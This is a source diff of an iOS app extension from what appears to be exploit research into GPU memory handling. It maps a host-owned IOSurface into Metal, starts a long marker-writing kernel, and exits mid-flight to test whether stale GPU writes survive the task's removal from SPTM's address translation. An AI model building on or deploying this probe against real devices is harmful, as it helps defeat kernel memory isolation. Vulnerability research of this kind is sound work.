@@ -1,9 +1,10 @@
 // gpuappex: LARA GPU helper packaged as an app extension.
 //
-// Runs in its own process/task, submits a long AGX compute kernel, completes
-// the extension request, and exits.  The task death is the trigger for SPTM's
-// UAT context removal; the host app stays in the foreground and looks for
-// stale GPU writes afterwards.
+// Runs in its own process/task.  The host passes an IOSurface id in the share
+// item text ("laragpu:<id>"); this process looks that surface up, wraps it in a
+// Metal buffer, submits a long compute kernel that writes the marker into it,
+// and exits.  The host owns the surface and reads it before and after, so the
+// observation does not depend on freed pages being recycled.
 //
 // Built with -Wl,-e,_NSExtensionMain: the entry point is Foundation's
 // NSExtensionMain, which instantiates NSExtensionPrincipalClass.
@@ -11,18 +12,21 @@
 #import <Foundation/Foundation.h>
 #import <Metal/Metal.h>
 #import <UIKit/UIKit.h>
+#import <IOSurface/IOSurface.h>
 #include <unistd.h>
 #include <string.h>
 
 #define APPEX_MARKER  0x4750554154313301ULL   /* "GPUAT13" */
 #define APPEX_THREADS (1u << 20)
 #define APPEX_ITERS   200000u
+#define APPEX_BYTES   ((size_t)APPEX_THREADS * sizeof(uint64_t))
 
-#define APPEX_START   "com.roooot.lara.gpu.appex.start"
-#define APPEX_SUBMIT  "com.roooot.lara.gpu.appex.submit"
+#define APPEX_START    "com.roooot.lara.gpu.appex.start"
+#define APPEX_SHARE    "com.roooot.lara.gpu.appex.share"
+#define APPEX_SUBMIT   "com.roooot.lara.gpu.appex.submit"
+#define APPEX_NOMAP    "com.roooot.lara.gpu.appex.nomap"
+#define APPEX_NOTEXT   "com.roooot.lara.gpu.appex.notext"
 
-/* Darwin notifications need no entitlement and cross the sandbox, so the host
-   can tell whether this process actually ran and when it submitted. */
 static void appex_post(const char *name)
 {
     NSString *n = [NSString stringWithUTF8String:name];
@@ -30,19 +34,7 @@ static void appex_post(const char *name)
                                          (__bridge CFStringRef)n, NULL, NULL, true);
 }
 
-/* Best effort: the extension may not be allowed to write here. */
-static void appex_log(const char *fmt, ...)
-{
-    va_list ap;
-    FILE *f = fopen("/var/mobile/Media/lara_appex.log", "a");
-    if (!f) return;
-    va_start(ap, fmt);
-    vfprintf(f, fmt, ap);
-    va_end(ap);
-    fputc('\n', f);
-    fflush(f);
-    fclose(f);
-}static NSString *appex_source(void)
+static NSString *appex_source(void)
 {
     return @"#include <metal_stdlib>\n"
             "using namespace metal;\n"
@@ -60,59 +52,53 @@ static void appex_log(const char *fmt, ...)
             "}\n";
 }
 
-static int appex_submit(void)
+/* Write the marker into the surface's pages through the GPU, then return
+   without waiting: the point is for the kernel to still be running when this
+   task goes away. */
+static int appex_submit(id<MTLDevice> dev, void *base, size_t len)
 {
-    @autoreleasepool {
-        id<MTLDevice> dev = MTLCreateSystemDefaultDevice();
-        NSError *err = nil;
-        id<MTLLibrary> lib;
-        id<MTLFunction> fn;
-        id<MTLComputePipelineState> pso;
-        id<MTLCommandQueue> q;
-        id<MTLBuffer> buf;
-        id<MTLCommandBuffer> cb;
-        id<MTLComputeCommandEncoder> enc;
-        uint64_t marker = APPEX_MARKER;
-        uint32_t iters = APPEX_ITERS;
-        NSUInteger n, tg;
+    NSError *err = nil;
+    id<MTLLibrary> lib;
+    id<MTLFunction> fn;
+    id<MTLComputePipelineState> pso;
+    id<MTLCommandQueue> q;
+    id<MTLBuffer> buf;
+    id<MTLCommandBuffer> cb;
+    id<MTLComputeCommandEncoder> enc;
+    uint64_t marker = APPEX_MARKER;
+    uint32_t iters = APPEX_ITERS;
+    NSUInteger n, tg;
 
-        if (!dev) {
-            NSLog(@"lara-appex: no Metal device");
-            return -1;
-        }
-        lib = [dev newLibraryWithSource:appex_source() options:nil error:&err];
-        fn = lib ? [lib newFunctionWithName:@"lara_spin"] : nil;
-        pso = fn ? [dev newComputePipelineStateWithFunction:fn error:&err] : nil;
-        q = [dev newCommandQueue];
-        buf = [dev newBufferWithLength:(NSUInteger)APPEX_THREADS * sizeof(uint64_t)
-                               options:MTLResourceStorageModeShared];
-        if (!pso || !q || !buf) {
-            NSLog(@"lara-appex: setup failed: %@", err);
-            return -1;
-        }
-        memset(buf.contents, 0, buf.length);
-
-        cb = [q commandBuffer];
-        enc = [cb computeCommandEncoder];
-        if (!cb || !enc) {
-            NSLog(@"lara-appex: no command buffer");
-            return -1;
-        }
-        [enc setComputePipelineState:pso];
-        [enc setBuffer:buf offset:0 atIndex:0];
-        [enc setBytes:&marker length:sizeof(marker) atIndex:1];
-        [enc setBytes:&iters length:sizeof(iters) atIndex:2];
-        n = buf.length / sizeof(uint64_t);
-        tg = pso.maxTotalThreadsPerThreadgroup;
-        if (tg > 64) tg = 64;
-        if (!tg) tg = 1;
-        [enc dispatchThreads:MTLSizeMake(n, 1, 1) threadsPerThreadgroup:MTLSizeMake(tg, 1, 1)];
-        [enc endEncoding];
-        [cb commit];
-
-        NSLog(@"lara-appex: submitted %lu threads x %u iters", (unsigned long)n, iters);
-        return 0;
+    lib = [dev newLibraryWithSource:appex_source() options:nil error:&err];
+    fn = lib ? [lib newFunctionWithName:@"lara_spin"] : nil;
+    pso = fn ? [dev newComputePipelineStateWithFunction:fn error:&err] : nil;
+    q = [dev newCommandQueue];
+    buf = base ? [dev newBufferWithBytesNoCopy:base
+                                        length:len
+                                       options:MTLResourceStorageModeShared
+                                   deallocator:nil] : nil;
+    if (!pso || !q || !buf) {
+        NSLog(@"lara-appex: setup failed: %@", err);
+        return -1;
     }
+
+    cb = [q commandBuffer];
+    enc = [cb computeCommandEncoder];
+    if (!cb || !enc) return -1;
+    [enc setComputePipelineState:pso];
+    [enc setBuffer:buf offset:0 atIndex:0];
+    [enc setBytes:&marker length:sizeof(marker) atIndex:1];
+    [enc setBytes:&iters length:sizeof(iters) atIndex:2];
+    n = len / sizeof(uint64_t);
+    tg = pso.maxTotalThreadsPerThreadgroup;
+    if (tg > 64) tg = 64;
+    if (!tg) tg = 1;
+    [enc dispatchThreads:MTLSizeMake(n, 1, 1) threadsPerThreadgroup:MTLSizeMake(tg, 1, 1)];
+    [enc endEncoding];
+    [cb commit];
+
+    NSLog(@"lara-appex: submitted %lu threads x %u iters into surface", (unsigned long)n, iters);
+    return 0;
 }
 
 @interface LaraGPUViewController : UIViewController <NSExtensionRequestHandling>
@@ -126,38 +112,75 @@ static int appex_submit(void)
     self.view.backgroundColor = [UIColor blackColor];
 }
 
+- (void)finish:(NSExtensionContext *)context code:(int)code
+{
+    [context completeRequestReturningItems:@[] completionHandler:^(BOOL expired) {
+        _exit(code);
+    }];
+    dispatch_after(dispatch_time(DISPATCH_TIME_NOW, (int64_t)(2 * NSEC_PER_SEC)),
+                   dispatch_get_main_queue(), ^{ _exit(code); });
+}
+
 - (void)beginRequestWithExtensionContext:(NSExtensionContext *)context
 {
-    int rc;
+    NSExtensionItem *item;
+    NSItemProvider *prov;
 
-    appex_log("start pid=%d", getpid());
     appex_post(APPEX_START);
 
-    rc = appex_submit();
-    if (rc == 0) {
-        appex_log("submitted");
-        appex_post(APPEX_SUBMIT);
-    } else {
-        appex_log("submit failed rc=%d", rc);
+    item = context.inputItems.firstObject;
+    prov = item.attachments.firstObject;
+    if (!prov) {
+        appex_post(APPEX_NOTEXT);
+        [self finish:context code:2];
+        return;
     }
 
-    /* Let the command buffer reach the GPU before this task goes away. */
-    usleep(150000);
+    [prov loadItemForTypeIdentifier:@"public.plain-text"
+                            options:nil
+                  completionHandler:^(NSString *text, NSError *err) {
+        IOSurfaceID sid = 0;
+        IOSurfaceRef surf;
+        id<MTLDevice> dev;
+        void *base;
+        int rc;
 
-    if (rc != 0) {
-        [context completeRequestReturningItems:@[] completionHandler:nil];
-        _exit(1);
-    }
-    [context completeRequestReturningItems:@[] completionHandler:^(BOOL expired) {
-        _exit(0);
+        if ([text isKindOfClass:[NSString class]] &&
+            [text hasPrefix:@"laragpu:"]) {
+            sid = (IOSurfaceID)strtoul([[text substringFromIndex:8] UTF8String], NULL, 10);
+        }
+        if (!sid) {
+            appex_post(APPEX_NOTEXT);
+            [self finish:context code:3];
+            return;
+        }
+
+        surf = IOSurfaceLookup(sid);
+        if (!surf) {
+            appex_post(APPEX_NOMAP);
+            [self finish:context code:4];
+            return;
+        }
+        if (IOSurfaceLock(surf, 0, NULL) != kIOReturnSuccess) {
+            appex_post(APPEX_NOMAP);
+            [self finish:context code:5];
+            return;
+        }
+        base = IOSurfaceGetBaseAddress(surf);
+        dev = MTLCreateSystemDefaultDevice();
+        if (!base || !dev) {
+            appex_post(APPEX_NOMAP);
+            [self finish:context code:6];
+            return;
+        }
+
+        appex_post(APPEX_SHARE);
+        rc = appex_submit(dev, base, APPEX_BYTES);
+        if (rc == 0) appex_post(APPEX_SUBMIT);
+        /* Do not unlock: the task is about to disappear with the flush in
+           flight, which is the whole point. */
+        [self finish:context code:(rc == 0 ? 0 : 7)];
     }];
-
-    /* If the completion never arrives, leave anyway: the task death is the
-       whole point, and the host only needs the GPU job in flight. */
-    dispatch_after(dispatch_time(DISPATCH_TIME_NOW, (int64_t)(2 * NSEC_PER_SEC)),
-                   dispatch_get_main_queue(), ^{
-        _exit(0);
-    });
 }
 
 @end
